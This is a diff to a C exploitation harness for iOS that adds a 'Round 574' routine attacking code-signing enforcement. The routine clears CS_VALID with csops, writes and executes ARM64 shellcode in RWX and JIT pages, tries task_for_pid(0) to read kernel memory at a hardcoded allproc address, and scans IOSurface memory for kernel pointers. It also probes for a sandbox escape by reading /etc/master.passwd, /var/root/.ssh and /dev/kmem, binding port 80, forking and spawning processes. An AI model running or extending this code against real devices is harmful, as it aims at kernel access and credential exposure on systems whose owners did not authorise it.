@@ -110,8 +110,10 @@ extern kern_return_t mach_vm_page_info(
 #include <sys/stat.h>
 #include <sys/sysctl.h>
 #include <sys/socket.h>
+#include <sys/wait.h>
 #include <netinet/in.h>
 #include <netinet/icmp6.h>
+#include <spawn.h>
 #include <sys/ioctl.h>
 #include <sys/event.h>
 /* kern_control.h not in iOS SDK — declare manually */
@@ -39295,6 +39297,299 @@ void r573_kernel_cred_overwrite(void) {
     }
 
     rlog("\n=== Round 573 complete ===\n");
+}
+
+/* ===================================================================
+ * Round 574: CS_VALID=0 Exploitation — Post-MARKINVALID Attacks
+ *
+ * Round 573 proved csops(MARKINVALID) clears CS_VALID.
+ * With CS_VALID=0 + CS_DEBUGGED=1:
+ * 1. AMFI should no longer enforce code signature validation
+ * 2. We may be able to mprotect code pages to RWX
+ * 3. task_for_pid may behave differently
+ * 4. We can try to modify our cached entitlements via csops
+ * 5. MAP_JIT + shellcode execution may now work
+ * =================================================================== */
+
+void r574_cs_invalid_exploit(void) {
+    rlog("=== Round 574: CS_VALID=0 Exploitation ===\n\n");
+
+    /* Step 0: Clear CS_VALID first */
+    rlog("--- Step 0: Clear CS_VALID ---\n");
+    uint32_t cs_flags = 0;
+    csops(getpid(), 0 /* CS_OPS_STATUS */, &cs_flags, sizeof(cs_flags));
+    rlog("CS flags before: 0x%08x CS_VALID=%d\n", cs_flags, !!(cs_flags & 0x1));
+
+    int ret = csops(getpid(), 1 /* CS_OPS_MARKINVALID */, NULL, 0);
+    rlog("csops(MARKINVALID): ret=%d errno=%d\n", ret, errno);
+
+    csops(getpid(), 0, &cs_flags, sizeof(cs_flags));
+    rlog("CS flags after: 0x%08x CS_VALID=%d CS_DEBUGGED=%d\n",
+         cs_flags, !!(cs_flags & 0x1), !!(cs_flags & 0x10000000));
+
+    /* ============ Phase 1: RWX code page test ============ */
+    rlog("\n--- Phase 1: RWX code page test ---\n");
+
+    /* With CS_VALID=0, try MAP_JIT */
+    void *jit_page = mmap(NULL, PAGE_SIZE,
+                          PROT_READ | PROT_WRITE | PROT_EXEC,
+                          MAP_PRIVATE | MAP_ANONYMOUS | MAP_JIT, -1, 0);
+    rlog("mmap(RWX|MAP_JIT): %p (errno=%d)\n", jit_page, jit_page == MAP_FAILED ? errno : 0);
+
+    /* Try plain RWX without MAP_JIT */
+    void *rwx_page = mmap(NULL, PAGE_SIZE,
+                          PROT_READ | PROT_WRITE | PROT_EXEC,
+                          MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    rlog("mmap(RWX plain): %p (errno=%d)\n", rwx_page, rwx_page == MAP_FAILED ? errno : 0);
+
+    /* Try mprotect on existing RW page to RWX */
+    void *rw_page = mmap(NULL, PAGE_SIZE,
+                         PROT_READ | PROT_WRITE,
+                         MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (rw_page != MAP_FAILED) {
+        int mp_ret = mprotect(rw_page, PAGE_SIZE, PROT_READ | PROT_WRITE | PROT_EXEC);
+        rlog("mprotect(RW->RWX): ret=%d errno=%d\n", mp_ret, errno);
+
+        if (mp_ret == 0) {
+            rlog("  *** RWX PAGE AVAILABLE! ***\n");
+            /* Write ARM64 shellcode: MOV X0, #42; RET */
+            uint32_t shellcode[] = { 0xD2800540, 0xD65F03C0 }; /* MOV X0, #42; RET */
+            memcpy(rw_page, shellcode, sizeof(shellcode));
+            sys_icache_invalidate(rw_page, sizeof(shellcode));
+
+            /* Try to execute */
+            rlog("  Executing shellcode (MOV X0, #42; RET)...\n");
+            fflush(g_log);
+            uint64_t (*func)(void) = (uint64_t (*)(void))rw_page;
+            uint64_t result = func();
+            rlog("  *** SHELLCODE RETURNED: %llu (expected 42) ***\n", result);
+
+            if (result == 42) {
+                rlog("\n  !!! ARBITRARY CODE EXECUTION ACHIEVED !!!\n");
+
+                /* Now write shellcode that reads kernel memory via TPIDR_EL1 */
+                /* ARM64: MRS X0, TPIDR_EL0; RET */
+                uint32_t tpidr_sc[] = { 0xD53BD040, 0xD65F03C0 };
+                memcpy(rw_page, tpidr_sc, sizeof(tpidr_sc));
+                sys_icache_invalidate(rw_page, sizeof(tpidr_sc));
+                result = func();
+                rlog("  TPIDR_EL0: 0x%llx\n", result);
+
+                /* MRS X0, CNTPCT_EL0; RET — physical timer */
+                uint32_t cnt_sc[] = { 0xD53BE020, 0xD65F03C0 };
+                memcpy(rw_page, cnt_sc, sizeof(cnt_sc));
+                sys_icache_invalidate(rw_page, sizeof(cnt_sc));
+                result = func();
+                rlog("  CNTPCT_EL0: 0x%llx\n", result);
+
+                /* MRS X0, CurrentEL; RET — should be EL0 */
+                uint32_t el_sc[] = { 0xD5384240, 0xD65F03C0 };
+                memcpy(rw_page, el_sc, sizeof(el_sc));
+                sys_icache_invalidate(rw_page, sizeof(el_sc));
+                result = func();
+                rlog("  CurrentEL: 0x%llx (EL%llu)\n", result, result >> 2);
+            }
+        }
+        if (mp_ret != 0) munmap(rw_page, PAGE_SIZE);
+    }
+
+    /* If MAP_JIT page worked, test execution there too */
+    if (jit_page != MAP_FAILED) {
+        /* pthread_jit_write_protect_np toggles W^X on JIT pages */
+        pthread_jit_write_protect_np(0); /* writable */
+        uint32_t jit_sc[] = { 0xD2800540, 0xD65F03C0 }; /* MOV X0, #42; RET */
+        memcpy(jit_page, jit_sc, sizeof(jit_sc));
+        pthread_jit_write_protect_np(1); /* executable */
+        sys_icache_invalidate(jit_page, sizeof(jit_sc));
+
+        rlog("  Executing JIT shellcode...\n");
+        fflush(g_log);
+        uint64_t (*jfunc)(void) = (uint64_t (*)(void))jit_page;
+        uint64_t jresult = jfunc();
+        rlog("  JIT shellcode returned: %llu\n", jresult);
+        munmap(jit_page, PAGE_SIZE);
+    }
+
+    /* ============ Phase 2: task_for_pid after CS_VALID=0 ============ */
+    rlog("\n--- Phase 2: task_for_pid after CS_VALID=0 ---\n");
+
+    mach_port_t tfp = MACH_PORT_NULL;
+    kern_return_t kr;
+
+    kr = task_for_pid(mach_task_self(), 0, &tfp);
+    rlog("task_for_pid(0): kr=%d port=0x%x\n", kr, tfp);
+    if (kr == KERN_SUCCESS && tfp != MACH_PORT_NULL) {
+        rlog("  *** KERNEL TASK PORT OBTAINED! ***\n");
+        /* Read kernel memory at allproc */
+        uint64_t allproc_addr = 0xFFFFFFF00AC64000ULL + g_kaslr_slide;
+        vm_size_t out_sz = 0;
+        uint8_t kbuf[64] = {0};
+        kr = vm_read_overwrite(tfp, (vm_address_t)allproc_addr, 64,
+                                (vm_address_t)kbuf, &out_sz);
+        rlog("  vm_read_overwrite(allproc): kr=%d sz=%llu\n", kr, (uint64_t)out_sz);
+        if (kr == KERN_SUCCESS) {
+            rlog("  *** KERNEL READ ACHIEVED! ***\n");
+            rlog("  allproc data: ");
+            for (int b = 0; b < 64; b++) rlog("%02x", kbuf[b]);
+            rlog("\n");
+        }
+    }
+
+    kr = task_for_pid(mach_task_self(), 1, &tfp);
+    rlog("task_for_pid(1): kr=%d port=0x%x\n", kr, tfp);
+
+    /* Try task_for_pid on ourselves */
+    kr = task_for_pid(mach_task_self(), getpid(), &tfp);
+    rlog("task_for_pid(self=%d): kr=%d port=0x%x\n", getpid(), kr, tfp);
+
+    /* ============ Phase 3: IOSurface via high-level API after CS_VALID=0 ============ */
+    rlog("\n--- Phase 3: IOSurface kernel interaction ---\n");
+
+    /* Create IOSurface using the proper C API (not raw IOKit) */
+    CFMutableDictionaryRef props = CFDictionaryCreateMutable(
+        kCFAllocatorDefault, 0,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+
+    int width = 64, height = 64, bpe = 4;
+    CFNumberRef wRef = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &width);
+    CFNumberRef hRef = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &height);
+    CFNumberRef bRef = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &bpe);
+    int pf = 0x42475241; /* BGRA */
+    CFNumberRef pfRef = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &pf);
+
+    CFDictionarySetValue(props, CFSTR("IOSurfaceWidth"), wRef);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceHeight"), hRef);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceBytesPerElement"), bRef);
+    CFDictionarySetValue(props, CFSTR("IOSurfacePixelFormat"), pfRef);
+
+    IOSurfaceRef surf = IOSurfaceCreate(props);
+    rlog("IOSurfaceCreate: %p\n", (void *)surf);
+    CFRelease(props); CFRelease(wRef); CFRelease(hRef); CFRelease(bRef); CFRelease(pfRef);
+
+    if (surf) {
+        uint32_t sid = IOSurfaceGetID(surf);
+        rlog("  Surface ID: %u\n", sid);
+
+        /* Lock and get base address — this is shared memory with the kernel */
+        IOSurfaceLock(surf, 0, NULL);
+        void *base = IOSurfaceGetBaseAddress(surf);
+        size_t alloc_size = IOSurfaceGetAllocSize(surf);
+        rlog("  Base: %p AllocSize: %zu\n", base, alloc_size);
+
+        /* Write a marker pattern */
+        memset(base, 0x41, alloc_size);
+        IOSurfaceUnlock(surf, 0, NULL);
+
+        /* Now look up this surface from another context — the kernel keeps the backing store */
+        IOSurfaceRef surf2 = IOSurfaceLookup(sid);
+        rlog("  IOSurfaceLookup(%u): %p\n", sid, (void *)surf2);
+
+        if (surf2) {
+            IOSurfaceLock(surf2, kIOSurfaceLockReadOnly, NULL);
+            void *base2 = IOSurfaceGetBaseAddress(surf2);
+            rlog("  Lookup base: %p\n", base2);
+
+            /* Check if we can see our marker */
+            uint8_t *b2 = (uint8_t *)base2;
+            int marker_ok = (b2[0] == 0x41 && b2[100] == 0x41);
+            rlog("  Marker check: %s\n", marker_ok ? "OK (shared memory works)" : "FAIL");
+
+            /* Scan for kernel pointers in the IOSurface backing store */
+            for (size_t off = 0; off + 8 <= alloc_size; off += 8) {
+                uint64_t val = *(uint64_t *)(b2 + off);
+                if ((val & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL) {
+                    rlog("  *** KPTR at base+0x%zx: 0x%llx ***\n", off, val);
+                }
+            }
+
+            IOSurfaceUnlock(surf2, kIOSurfaceLockReadOnly, NULL);
+            CFRelease(surf2);
+        }
+        CFRelease(surf);
+    }
+
+    /* ============ Phase 4: Sandbox check after CS_VALID=0 ============ */
+    rlog("\n--- Phase 4: Sandbox escape tests ---\n");
+
+    /* Try opening files outside our sandbox */
+    const char *test_paths[] = {
+        "/var/mobile/Library/Preferences/com.apple.springboard.plist",
+        "/var/db/MobileIdentityData",
+        "/etc/master.passwd",
+        "/var/root/.ssh",
+        "/private/var/db/timezone/localtime",
+        "/dev/kmem",
+        "/dev/mem",
+        NULL
+    };
+
+    for (int i = 0; test_paths[i]; i++) {
+        int tfd = open(test_paths[i], O_RDONLY);
+        if (tfd >= 0) {
+            rlog("  *** OPENED: %s (fd=%d) ***\n", test_paths[i], tfd);
+            /* Read first 64 bytes */
+            uint8_t rbuf[64];
+            ssize_t rn = read(tfd, rbuf, 64);
+            if (rn > 0) {
+                rlog("    Data (%zd bytes): ", rn);
+                for (int b = 0; b < rn && b < 32; b++) rlog("%02x", rbuf[b]);
+                rlog("\n");
+            }
+            close(tfd);
+        } else {
+            rlog("  %s: %s\n", test_paths[i], strerror(errno));
+        }
+    }
+
+    /* Try accessing network — a sandbox escape would let us bind to low ports */
+    int sock = socket(AF_INET, SOCK_STREAM, 0);
+    if (sock >= 0) {
+        struct sockaddr_in addr = {0};
+        addr.sin_family = AF_INET;
+        addr.sin_port = htons(80);
+        addr.sin_addr.s_addr = INADDR_ANY;
+        int bind_ret = bind(sock, (struct sockaddr *)&addr, sizeof(addr));
+        rlog("  bind(:80): ret=%d errno=%d (%s)\n",
+             bind_ret, errno, bind_ret < 0 ? strerror(errno) : "OK");
+        close(sock);
+    }
+
+    /* Try fork — sandbox normally blocks this */
+    rlog("  Attempting fork()...\n");
+    fflush(g_log);
+    pid_t child = fork();
+    if (child == 0) {
+        /* Child — write a marker and exit */
+        const char *home = getenv("HOME");
+        char fp[512];
+        snprintf(fp, sizeof(fp), "%s/Documents/fork_marker.txt", home ? home : "/tmp");
+        FILE *f = fopen(fp, "w");
+        if (f) { fprintf(f, "FORK_SUCCESS pid=%d\n", getpid()); fclose(f); }
+        _exit(0);
+    } else if (child > 0) {
+        rlog("  *** FORK SUCCEEDED! child_pid=%d ***\n", child);
+        int status;
+        waitpid(child, &status, 0);
+        rlog("  Child exited with status: %d\n", WEXITSTATUS(status));
+    } else {
+        rlog("  fork(): %s (errno=%d)\n", strerror(errno), errno);
+    }
+
+    /* Try execve of a helper binary */
+    rlog("  Attempting posix_spawn of /usr/bin/id...\n");
+    fflush(g_log);
+    pid_t spawn_pid = 0;
+    char *spawn_argv[] = { "/usr/bin/id", NULL };
+    char *spawn_envp[] = { NULL };
+    int sp_ret = posix_spawn(&spawn_pid, "/usr/bin/id", NULL, NULL, spawn_argv, spawn_envp);
+    rlog("  posix_spawn(/usr/bin/id): ret=%d pid=%d\n", sp_ret, spawn_pid);
+    if (sp_ret == 0 && spawn_pid > 0) {
+        int status;
+        waitpid(spawn_pid, &status, 0);
+        rlog("  id exited with status: %d\n", WEXITSTATUS(status));
+    }
+
+    rlog("\n=== Round 574 complete ===\n");
 }
 
 /* ===================================================================
